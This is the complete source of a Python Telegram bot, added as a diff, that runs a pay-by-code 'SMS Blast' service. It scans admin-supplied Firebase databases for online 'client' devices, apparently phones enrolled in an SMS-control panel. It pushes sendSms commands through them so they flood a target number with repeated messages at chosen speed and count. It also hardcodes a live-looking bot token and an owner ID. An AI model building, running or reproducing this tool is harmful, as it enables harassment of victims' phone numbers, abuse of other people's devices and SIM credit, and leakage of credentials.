@@ -1,0 +1,846 @@
+import asyncio
+import json
+import os
+import time
+import logging
+import random
+import string
+from datetime import datetime
+
+import aiohttp
+from aiogram import Bot, Dispatcher, F, Router
+from aiogram.types import (
+    Message, CallbackQuery,
+    InlineKeyboardMarkup, InlineKeyboardButton,
+    BufferedInputFile
+)
+from aiogram.filters import Command, CommandStart
+from aiogram.fsm.context import FSMContext
+from aiogram.fsm.state import State, StatesGroup
+from aiogram.fsm.storage.memory import MemoryStorage
+
+# =================================================
+# CONFIG
+# =================================================
+
+BOT_TOKEN = "8434134360:AAEQ3CWPUK_FgIGlrxiw-bxVijtOZnbGV6c"
+MAIN_OWNER = 7651030474
+_DATA_FILE = "simplebot.json"
+
+SPEED_FAST = 0.05
+SPEED_MEDIUM = 0.2
+SPEED_SLOW = 0.5
+SPEED_DEFAULT = SPEED_MEDIUM
+
+logging.basicConfig(level=logging.INFO, format="%(asctime)s [%(levelname)s] %(message)s")
+log = logging.getLogger("SimpleBot")
+
+USER_SESSIONS = {}
+SESSIONS_LOCK = asyncio.Lock()
+CACHED_DEVICES = []
+SCAN_LOCK = asyncio.Lock()
+PROTECTED_NUMBERS = {}
+
+# =================================================
+# EMOJIS
+# =================================================
+
+FIRE = "🔥"
+STAR = "⭐"
+ROCKET = "🚀"
+CROWN = "👑"
+SHIELD = "🛡"
+MONEY = "💰"
+PHONE = "📱"
+CHECK = "✅"
+CROSS = "❌"
+WARNING = "⚠️"
+LOCK = "🔒"
+GIFT = "🎁"
+BELL = "🔔"
+GEAR = "⚙️"
+
+# =================================================
+# DATA FUNCTIONS
+# =================================================
+
+def default_data():
+    return {
+        "admins": [MAIN_OWNER],
+        "banned": [],
+        "firebases": [],
+        "users": {},
+        "stats": {"total_sent": 0},
+        "redeem_codes": {},
+        "protected_numbers": {}
+    }
+
+def load():
+    if os.path.exists(_DATA_FILE):
+        try:
+            with open(_DATA_FILE, "r") as f:
+                data = json.load(f)
+            default = default_data()
+            for k, v in default.items():
+                if k not in data:
+                    data[k] = v
+            global PROTECTED_NUMBERS
+            PROTECTED_NUMBERS = data.get("protected_numbers", {})
+            return data
+        except:
+            pass
+    d = default_data()
+    save(d)
+    return d
+
+def save(d):
+    d["protected_numbers"] = PROTECTED_NUMBERS
+    with open(_DATA_FILE, "w") as f:
+        json.dump(d, f, indent=2)
+
+def reg_user(uid, name, d):
+    k = str(uid)
+    if k not in d["users"]:
+        d["users"][k] = {"name": name, "uses": 0, "joined_at": int(time.time())}
+        return True
+    return False
+
+def is_admin(uid, d):
+    return uid in d.get("admins", []) or uid == MAIN_OWNER
+
+def is_banned(uid, d):
+    return uid in d.get("banned", [])
+
+def fmt_time(ts):
+    return datetime.fromtimestamp(ts).strftime("%d/%m/%Y %H:%M")
+
+# =================================================
+# STATES
+# =================================================
+
+class S(StatesGroup):
+    send_number = State()
+    send_message = State()
+    send_speed = State()
+    send_count = State()
+    admin_send_number = State()
+    admin_send_message = State()
+    admin_send_speed = State()
+    admin_send_count = State()
+    redeem_code = State()
+    add_firebase = State()
+    add_admin = State()
+    ban_user = State()
+    unban_user = State()
+    broadcast = State()
+    gen_redeem = State()
+
+# =================================================
+# KEYBOARDS
+# =================================================
+
+def user_kb():
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text="📤 Send SMS", callback_data="user:send")],
+        [InlineKeyboardButton(text="🎁 Redeem", callback_data="user:redeem")],
+        [InlineKeyboardButton(text="📊 My Stats", callback_data="user:stats")]
+    ])
+
+def admin_kb():
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text="📤 Send SMS", callback_data="admin:send")],
+        [InlineKeyboardButton(text="🔥 Firebase Add", callback_data="admin:fb:add")],
+        [InlineKeyboardButton(text="🗑 Firebase Remove", callback_data="admin:fb:remove")],
+        [InlineKeyboardButton(text="🎁 Generate Redeem", callback_data="admin:redeem:gen")],
+        [InlineKeyboardButton(text="👥 Users", callback_data="admin:users")],
+        [InlineKeyboardButton(text="🚫 Ban/Unban", callback_data="admin:ban")],
+        [InlineKeyboardButton(text="📢 Broadcast", callback_data="admin:broadcast")],
+        [InlineKeyboardButton(text="🔄 Refresh", callback_data="admin:refresh")]
+    ])
+
+def speed_kb(prefix):
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text="🚀 Fast", callback_data=f"{prefix}:speed:fast"),
+         InlineKeyboardButton(text="⚡ Medium", callback_data=f"{prefix}:speed:medium"),
+         InlineKeyboardButton(text="🐢 Slow", callback_data=f"{prefix}:speed:slow")]
+    ])
+
+def back_btn(callback):
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text="🔙 Back", callback_data=callback)]
+    ])
+
+# =================================================
+# FIREBASE FUNCTIONS
+# =================================================
+
+def normalize_url(url):
+    url = url.strip()
+    if url.endswith('/'):
+        url = url[:-1]
+    return url
+
+async def get_all_online_devices(d):
+    fbs = d.get("firebases", [])
+    if not fbs:
+        return []
+    
+    results = []
+    async def fetch_fb(fb):
+        try:
+            url = fb["url"].rstrip("/") + "/clients.json?shallow=true"
+            async with aiohttp.ClientSession() as s:
+                async with s.get(url, timeout=10) as r:
+                    if r.status != 200:
+                        return
+                    data = await r.json()
+                    if not data:
+                        return
+                    for dev_id in data.keys():
+                        dev_url = fb["url"].rstrip("/") + f"/clients/{dev_id}.json"
+                        try:
+                            async with s.get(dev_url, timeout=8) as r2:
+                                if r2.status == 200:
+                                    dev_data = await r2.json()
+                                    if dev_data and (dev_data.get("online") or dev_data.get("isOnline") or dev_data.get("status") == "online"):
+                                        results.append({
+                                            "fb_id": fb["id"],
+                                            "fb_url": fb["url"],
+                                            "fb_label": fb.get("label", fb["url"][:30]),
+                                            "dev_id": dev_id,
+                                            "dev_name": dev_data.get("deviceName", dev_id[:16]),
+                                            "sims": dev_data.get("sims", [{"simSlotIndex": 0}])
+                                        })
+                        except:
+                            pass
+        except:
+            pass
+    
+    await asyncio.gather(*[fetch_fb(fb) for fb in fbs])
+    return results
+
+async def send_sms_via_device(fb_url, dev_id, sim_slot, to, message):
+    try:
+        url = fb_url.rstrip("/") + f"/clients/{dev_id}/webhookEvent/sendSms.json"
+        payload = {
+            "from": sim_slot,
+            "to": to.strip(),
+            "message": message.strip(),
+            "isSended": False,
+            "timestamp": int(time.time())
+        }
+        async with aiohttp.ClientSession() as s:
+            async with s.put(url, json=payload, timeout=6) as r:
+                return r.status < 300
+    except:
+        return False
+
+# =================================================
+# SMS BLAST ENGINE
+# =================================================
+
+class UserSession:
+    def __init__(self, uid):
+        self.uid = uid
+        self.cancelled = False
+        self.sent = 0
+        self.failed = 0
+        self.task = None
+        self.start_time = time.time()
+        self.lock = asyncio.Lock()
+
+async def run_sms_blast(bot, msg, uid, number, message, count, devices, speed):
+    async with SESSIONS_LOCK:
+        if uid in USER_SESSIONS:
+            old = USER_SESSIONS[uid]
+            if old.task and not old.task.done():
+                await msg.answer(f"{WARNING} Already sending!")
+                return
+        session = UserSession(uid)
+        USER_SESSIONS[uid] = session
+    
+    progress = await msg.answer(f"{ROCKET} Sending...")
+    
+    sent = 0
+    failed = 0
+    left = count
+    
+    for device in devices:
+        if left <= 0 or session.cancelled:
+            break
+        
+        sims = device.get("sims", [{"simSlotIndex": 0}])
+        for sim in sims:
+            if left <= 0 or session.cancelled:
+                break
+            
+            ok = await send_sms_via_device(
+                device["fb_url"],
+                device["dev_id"],
+                sim.get("simSlotIndex", 0),
+                number,
+                message
+            )
+            
+            if ok:
+                sent += 1
+            else:
+                failed += 1
+            left -= 1
+            
+            if (sent + failed) % 5 == 0 or left == 0:
+                try:
+                    await progress.edit_text(
+                        f"{ROCKET} Sending...\n"
+                        f"✅ Sent: {sent}\n"
+                        f"❌ Failed: {failed}\n"
+                        f"📊 Left: {left}"
+                    )
+                except:
+                    pass
+            
+            await asyncio.sleep(speed)
+    
+    session.sent = sent
+    session.failed = failed
+    
+    d = load()
+    k = str(uid)
+    if k in d["users"]:
+        d["users"][k]["uses"] = d["users"][k].get("uses", 0) + sent
+    d["stats"]["total_sent"] = d["stats"].get("total_sent", 0) + sent
+    save(d)
+    
+    async with SESSIONS_LOCK:
+        if uid in USER_SESSIONS:
+            del USER_SESSIONS[uid]
+    
+    await progress.edit_text(
+        f"{CHECK if sent > 0 else CROSS} SMS Blast Complete!\n"
+        f"📱 To: {number}\n"
+        f"✅ Sent: {sent}\n"
+        f"❌ Failed: {failed}\n"
+        f"⏱️ Time: {int(time.time() - session.start_time)}s"
+    )
+
+# =================================================
+# BACKGROUND SCANNER
+# =================================================
+
+async def background_scanner(bot):
+    global CACHED_DEVICES
+    while True:
+        try:
+            d = load()
+            CACHED_DEVICES = await get_all_online_devices(d)
+            log.info(f"Scanner: {len(CACHED_DEVICES)} devices online")
+        except Exception as e:
+            log.error(f"Scanner error: {e}")
+        await asyncio.sleep(60)
+
+# =================================================
+# ROUTER
+# =================================================
+
+router = Router()
+
+# =================================================
+# START COMMAND
+# =================================================
+
+@router.message(CommandStart())
+async def start_cmd(msg: Message, state: FSMContext):
+    await state.clear()
+    uid = msg.from_user.id
+    name = msg.from_user.full_name or "User"
+    d = load()
+    reg_user(uid, name, d)
+    save(d)
+    
+    if is_banned(uid, d):
+        await msg.answer(f"{CROSS} You are banned!")
+        return
+    
+    if is_admin(uid, d):
+        await msg.answer(
+            f"{SHIELD} Admin Panel\n\n"
+            f"Total Users: {len(d['users'])}\n"
+            f"Firebases: {len(d['firebases'])}\n"
+            f"Total Sent: {d['stats'].get('total_sent', 0)}",
+            reply_markup=admin_kb()
+        )
+    else:
+        await msg.answer(
+            f"{PHONE} SMS Blast Bot\n\n"
+            f"👤 {name}\n"
+            f"📤 Sent: {d['users'].get(str(uid), {}).get('uses', 0)}\n\n"
+            f"Use buttons below!",
+            reply_markup=user_kb()
+        )
+
+# =================================================
+# USER - SEND SMS
+# =================================================
+
+@router.callback_query(F.data == "user:send")
+async def user_send(cq: CallbackQuery, state: FSMContext):
+    d = load()
+    if is_banned(cq.from_user.id, d):
+        await cq.answer("You are banned!", True)
+        return
+    
+    await state.set_state(S.send_number)
+    await cq.message.edit_text(
+        f"{PHONE} Send SMS\n\nEnter number:\nExample: +919876543210",
+        reply_markup=back_btn("user:back")
+    )
+
+@router.message(S.send_number)
+async def user_got_number(msg: Message, state: FSMContext):
+    number = msg.text.strip()
+    if not number.replace("+", "").replace(" ", "").isdigit() or len(number) < 7:
+        await msg.answer(f"{CROSS} Invalid number!")
+        return
+    
+    if number in PROTECTED_NUMBERS:
+        await msg.answer(f"{LOCK} This number is protected!")
+        return
+    
+    await state.update_data(number=number)
+    await state.set_state(S.send_message)
+    await msg.answer(f"{PHONE} Number: {number}\n\nSend your message:")
+
+@router.message(S.send_message)
+async def user_got_message(msg: Message, state: FSMContext):
+    await state.update_data(message=msg.text.strip())
+    await state.set_state(S.send_speed)
+    await msg.answer("Select speed:", reply_markup=speed_kb("user"))
+
+@router.callback_query(F.data.in_({"user:speed:fast", "user:speed:medium", "user:speed:slow"}))
+async def user_speed(cq: CallbackQuery, state: FSMContext):
+    speed_map = {
+        "user:speed:fast": SPEED_FAST,
+        "user:speed:medium": SPEED_MEDIUM,
+        "user:speed:slow": SPEED_SLOW
+    }
+    speed = speed_map.get(cq.data, SPEED_MEDIUM)
+    await state.update_data(speed=speed)
+    await state.set_state(S.send_count)
+    await cq.message.edit_text("How many SMS to send?")
+
+@router.message(S.send_count)
+async def user_got_count(msg: Message, state: FSMContext):
+    try:
+        count = int(msg.text.strip())
+        if count < 1:
+            raise ValueError
+    except:
+        await msg.answer(f"{CROSS} Send a number!")
+        return
+    
+    data = await state.get_data()
+    d = load()
+    devices = await get_all_online_devices(d)
+    if not devices:
+        await msg.answer(f"{CROSS} No online devices!")
+        return
+    
+    await state.clear()
+    await run_sms_blast(
+        msg.bot, msg, msg.from_user.id,
+        data["number"], data["message"],
+        count, devices, data.get("speed", SPEED_MEDIUM)
+    )
+
+# =================================================
+# USER - REDEEM
+# =================================================
+
+@router.callback_query(F.data == "user:redeem")
+async def user_redeem(cq: CallbackQuery, state: FSMContext):
+    await state.set_state(S.redeem_code)
+    await cq.message.edit_text(
+        f"{GIFT} Enter redeem code:",
+        reply_markup=back_btn("user:back")
+    )
+
+@router.message(S.redeem_code)
+async def user_redeem_done(msg: Message, state: FSMContext):
+    d = load()
+    code = msg.text.strip().upper()
+    
+    codes = d.get("redeem_codes", {})
+    if code not in codes:
+        await msg.answer(f"{CROSS} Invalid code!")
+        return
+    
+    data = codes[code]
+    if data.get("uses_left", 0) <= 0:
+        await msg.answer(f"{CROSS} Code expired!")
+        return
+    
+    uid = msg.from_user.id
+    if uid in data.get("used_by", []):
+        await msg.answer(f"{CROSS} Already used!")
+        return
+    
+    data["uses_left"] = data.get("uses_left", 1) - 1
+    data.setdefault("used_by", []).append(uid)
+    save(d)
+    await state.clear()
+    
+    await msg.answer(
+        f"{GIFT} Code redeemed!\n\n"
+        f"🎉 Congratulations!",
+        reply_markup=back_btn("user:back")
+    )
+
+# =================================================
+# USER - STATS
+# =================================================
+
+@router.callback_query(F.data == "user:stats")
+async def user_stats(cq: CallbackQuery):
+    d = load()
+    uid = cq.from_user.id
+    udata = d["users"].get(str(uid), {})
+    await cq.message.edit_text(
+        f"📊 Your Stats\n\n"
+        f"📤 SMS Sent: {udata.get('uses', 0)}\n"
+        f"📅 Joined: {fmt_time(udata.get('joined_at', 0))}",
+        reply_markup=back_btn("user:back")
+    )
+
+@router.callback_query(F.data == "user:back")
+async def user_back(cq: CallbackQuery, state: FSMContext):
+    await state.clear()
+    d = load()
+    uid = cq.from_user.id
+    name = d["users"].get(str(uid), {}).get("name", "User")
+    await cq.message.edit_text(
+        f"{PHONE} SMS Blast Bot\n\n"
+        f"👤 {name}\n"
+        f"📤 Sent: {d['users'].get(str(uid), {}).get('uses', 0)}",
+        reply_markup=user_kb()
+    )
+
+# =================================================
+# ADMIN - SEND SMS
+# =================================================
+
+@router.callback_query(F.data == "admin:send")
+async def admin_send(cq: CallbackQuery, state: FSMContext):
+    d = load()
+    if not is_admin(cq.from_user.id, d):
+        await cq.answer("Admin only!", True)
+        return
+    
+    await state.set_state(S.admin_send_number)
+    await cq.message.edit_text(
+        f"{SHIELD} Admin Send SMS\n\nEnter number:",
+        reply_markup=back_btn("admin:back")
+    )
+
+@router.message(S.admin_send_number)
+async def admin_got_number(msg: Message, state: FSMContext):
+    number = msg.text.strip()
+    if not number.replace("+", "").replace(" ", "").isdigit():
+        await msg.answer(f"{CROSS} Invalid!")
+        return
+    await state.update_data(number=number)
+    await state.set_state(S.admin_send_message)
+    await msg.answer(f"Number: {number}\n\nMessage:")
+
+@router.message(S.admin_send_message)
+async def admin_got_message(msg: Message, state: FSMContext):
+    await state.update_data(message=msg.text.strip())
+    await state.set_state(S.admin_send_speed)
+    await msg.answer("Speed:", reply_markup=speed_kb("admin"))
+
+@router.callback_query(F.data.in_({"admin:speed:fast", "admin:speed:medium", "admin:speed:slow"}))
+async def admin_speed(cq: CallbackQuery, state: FSMContext):
+    speed_map = {
+        "admin:speed:fast": SPEED_FAST,
+        "admin:speed:medium": SPEED_MEDIUM,
+        "admin:speed:slow": SPEED_SLOW
+    }
+    speed = speed_map.get(cq.data, SPEED_MEDIUM)
+    await state.update_data(speed=speed)
+    await state.set_state(S.admin_send_count)
+    await cq.message.edit_text("How many SMS?")
+
+@router.message(S.admin_send_count)
+async def admin_got_count(msg: Message, state: FSMContext):
+    try:
+        count = int(msg.text.strip())
+    except:
+        await msg.answer("Send number!")
+        return
+    
+    data = await state.get_data()
+    d = load()
+    devices = await get_all_online_devices(d)
+    if not devices:
+        await msg.answer("No online devices!")
+        return
+    
+    await state.clear()
+    await run_sms_blast(
+        msg.bot, msg, msg.from_user.id,
+        data["number"], data["message"],
+        count, devices, data.get("speed", SPEED_MEDIUM)
+    )
+
+# =================================================
+# ADMIN - FIREBASE ADD
+# =================================================
+
+@router.callback_query(F.data == "admin:fb:add")
+async def admin_fb_add(cq: CallbackQuery, state: FSMContext):
+    d = load()
+    if not is_admin(cq.from_user.id, d):
+        await cq.answer("Admin only!", True)
+        return
+    
+    await state.set_state(S.add_firebase)
+    await cq.message.edit_text(
+        f"{FIRE} Add Firebase\n\nSend URL:\nFormat: Label | https://project.firebaseio.com",
+        reply_markup=back_btn("admin:back")
+    )
+
+@router.message(S.add_firebase)
+async def admin_fb_add_done(msg: Message, state: FSMContext):
+    d = load()
+    text = msg.text.strip()
+    
+    if "|" in text:
+        parts = text.split("|", 1)
+        label = parts[0].strip()
+        url = parts[1].strip()
+    else:
+        url = text
+        label = url.replace("https://", "").split(".")[0][:20]
+    
+    url = normalize_url(url)
+    if not url.startswith("http"):
+        await msg.answer(f"{CROSS} Invalid URL!")
+        return
+    
+    fbs = d.get("firebases", [])
+    if any(fb["url"] == url for fb in fbs):
+        await msg.answer(f"{WARNING} Already added!")
+        await state.clear()
+        return
+    
+    fbs.append({
+        "id": str(int(time.time())),
+        "url": url,
+        "label": label,
+        "added_at": int(time.time())
+    })
+    d["firebases"] = fbs
+    save(d)
+    await state.clear()
+    await msg.answer(f"{CHECK} Added!\n{label}\n{url}", reply_markup=back_btn("admin:back"))
+
+# =================================================
+# ADMIN - FIREBASE REMOVE
+# =================================================
+
+@router.callback_query(F.data == "admin:fb:remove")
+async def admin_fb_remove(cq: CallbackQuery):
+    d = load()
+    if not is_admin(cq.from_user.id, d):
+        await cq.answer("Admin only!", True)
+        return
+    
+    fbs = d.get("firebases", [])
+    if not fbs:
+        await cq.answer("No firebases!", True)
+        return
+    
+    rows = []
+    for fb in fbs:
+        label = fb.get("label", fb["url"][:20])
+        rows.append([InlineKeyboardButton(
+            text=f"{CROSS} {label}",
+            callback_data=f"fb:del:{fb['id']}"
+        )])
+    rows.append([InlineKeyboardButton(text="🔙 Back", callback_data="admin:back")])
+    
+    await cq.message.edit_text(
+        f"{FIRE} Remove Firebase\n\nSelect one to remove:",
+        reply_markup=InlineKeyboardMarkup(inline_keyboard=rows)
+    )
+
+@router.callback_query(F.data.startswith("fb:del:"))
+async def fb_del(cq: CallbackQuery):
+    d = load()
+    fb_id = cq.data.split(":")[2]
+    d["firebases"] = [fb for fb in d["firebases"] if fb["id"] != fb_id]
+    save(d)
+    await cq.answer("🗑 Removed!")
+    await admin_fb_remove(cq)
+
+# =================================================
+# ADMIN - GENERATE REDEEM
+# =================================================
+
+@router.callback_query(F.data == "admin:redeem:gen")
+async def admin_redeem_gen(cq: CallbackQuery, state: FSMContext):
+    d = load()
+    if not is_admin(cq.from_user.id, d):
+        await cq.answer("Admin only!", True)
+        return
+    
+    await state.set_state(S.gen_redeem)
+    await cq.message.edit_text(
+        f"{GIFT} Generate Redeem Code\n\nEnter number of uses:",
+        reply_markup=back_btn("admin:back")
+    )
+
+@router.message(S.gen_redeem)
+async def admin_redeem_gen_done(msg: Message, state: FSMContext):
+    try:
+        uses = int(msg.text.strip())
+        if uses < 1:
+            raise ValueError
+    except:
+        await msg.answer(f"{CROSS} Send a number!")
+        return
+    
+    d = load()
+    code = "GIFT" + "".join(random.choices(string.ascii_uppercase + string.digits, k=8))
+    d.setdefault("redeem_codes", {})[code] = {
+        "uses_left": uses,
+        "created_at": int(time.time()),
+        "used_by": []
+    }
+    save(d)
+    await state.clear()
+    
+    await msg.answer(
+        f"{GIFT} Redeem Code Generated!\n\n"
+        f"Code: <code>{code}</code>\n"
+        f"Uses: {uses}\n\n"
+        f"Send this code to users!",
+        parse_mode="HTML",
+        reply_markup=back_btn("admin:back")
+    )
+
+# =================================================
+# ADMIN - USERS
+# =================================================
+
+@router.callback_query(F.data == "admin:users")
+async def admin_users(cq: CallbackQuery):
+    d = load()
+    users = d.get("users", {})
+    text = f"👥 Users ({len(users)})\n\n"
+    for i, (uid, data) in enumerate(list(users.items())[:30], 1):
+        text += f"{i}. {data.get('name', 'Unknown')[:15]} | {uid} | 📤{data.get('uses', 0)}\n"
+    if len(users) > 30:
+        text += f"\n... and {len(users)-30} more"
+    await cq.message.edit_text(text, reply_markup=back_btn("admin:back"))
+
+# =================================================
+# ADMIN - BAN
+# =================================================
+
+@router.callback_query(F.data == "admin:ban")
+async def admin_ban(cq: CallbackQuery, state: FSMContext):
+    d = load()
+    if not is_admin(cq.from_user.id, d):
+        await cq.answer("Admin only!", True)
+        return
+    
+    await state.set_state(S.ban_user)
+    await cq.message.edit_text(
+        "🚫 Ban User\n\nEnter User ID to ban:",
+        reply_markup=back_btn("admin:back")
+    )
+
+@router.message(S.ban_user)
+async def admin_ban_do(msg: Message, state: FSMContext):
+    try:
+        uid = int(msg.text.strip())
+        d = load()
+        if uid not in d["banned"]:
+            d["banned"].append(uid)
+            save(d)
+        await state.clear()
+        await msg.answer(f"{CROSS} Banned: {uid}", reply_markup=back_btn("admin:back"))
+    except:
+        await msg.answer("Send valid User ID!")
+
+# =================================================
+# ADMIN - BROADCAST
+# =================================================
+
+@router.callback_query(F.data == "admin:broadcast")
+async def admin_broadcast(cq: CallbackQuery, state: FSMContext):
+    d = load()
+    if not is_admin(cq.from_user.id, d):
+        await cq.answer("Admin only!", True)
+        return
+    
+    await state.set_state(S.broadcast)
+    await cq.message.edit_text(
+        "📢 Broadcast\n\nSend your message:",
+        reply_markup=back_btn("admin:back")
+    )
+
+@router.message(S.broadcast)
+async def admin_broadcast_do(msg: Message, state: FSMContext):
+    d = load()
+    text = msg.text or "Broadcast"
+    ok = 0
+    for uid_str in d.get("users", {}):
+        try:
+            await msg.bot.send_message(int(uid_str), f"{BELL} {text}")
+            ok += 1
+            await asyncio.sleep(0.05)
+        except:
+            pass
+    await state.clear()
+    await msg.answer(f"{CHECK} Broadcast sent to {ok} users", reply_markup=back_btn("admin:back"))
+
+# =================================================
+# ADMIN - BACK
+# =================================================
+
+@router.callback_query(F.data == "admin:back")
+async def admin_back(cq: CallbackQuery, state: FSMContext):
+    await state.clear()
+    d = load()
+    await cq.message.edit_text(
+        f"{SHIELD} Admin Panel\n\n"
+        f"Total Users: {len(d['users'])}\n"
+        f"Firebases: {len(d['firebases'])}\n"
+        f"Total Sent: {d['stats'].get('total_sent', 0)}",
+        reply_markup=admin_kb()
+    )
+
+@router.callback_query(F.data == "admin:refresh")
+async def admin_refresh(cq: CallbackQuery):
+    await cq.answer("✅ Refreshed!", True)
+    await admin_back(cq, None)
+
+# =================================================
+# MAIN
+# =================================================
+
+async def main():
+    bot = Bot(token=BOT_TOKEN)
+    dp = Dispatcher(storage=MemoryStorage())
+    dp.include_router(router)
+    
+    asyncio.create_task(background_scanner(bot))
+    
+    await bot.send_message(MAIN_OWNER, f"{ROCKET} Simple Bot Started!")
+    log.info("Bot started!")
+    
+    await dp.start_polling(bot)
+
+if __name__ == "__main__":
+    asyncio.run(main())
